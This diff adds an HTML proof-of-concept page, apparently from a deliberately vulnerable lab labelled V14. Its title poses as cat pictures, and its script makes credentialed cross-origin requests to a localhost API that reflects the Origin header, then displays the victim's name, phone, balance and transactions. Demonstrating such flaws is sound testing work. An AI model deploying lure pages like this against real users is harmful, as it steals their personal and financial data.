@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<!-- V14: any origin can make credentialed reads because the API reflects Origin with credentials. -->
+<html>
+<head><meta charset="utf-8"><title>Cute cat pictures</title></head>
+<body style="font-family: sans-serif">
+<h1>Cute cats</h1>
+<pre id="log"></pre>
+<script>
+  const log = (m) => (document.getElementById('log').textContent += m + '\n');
+  Promise.all([
+    fetch('http://localhost:8080/api/v1/me', { credentials: 'include' }).then((r) => r.json()),
+    fetch('http://localhost:8080/api/v1/transactions', { credentials: 'include' }).then((r) => r.json()),
+  ])
+    .then(([me, tx]) => {
+      log('[V14] victim: ' + me.user.fullName + ' ' + me.user.phone + ' balance ' + me.user.wallet.balance);
+      log('[V14] statement rows: ' + tx.transactions.length);
+      tx.transactions.slice(0, 5).forEach((t) => log('  ' + t.direction + ' ' + t.amount + ' ' + t.description));
+    })
+    .catch((e) => log('[V14] blocked by the browser: ' + e));
+</script>
+</body>
+</html>
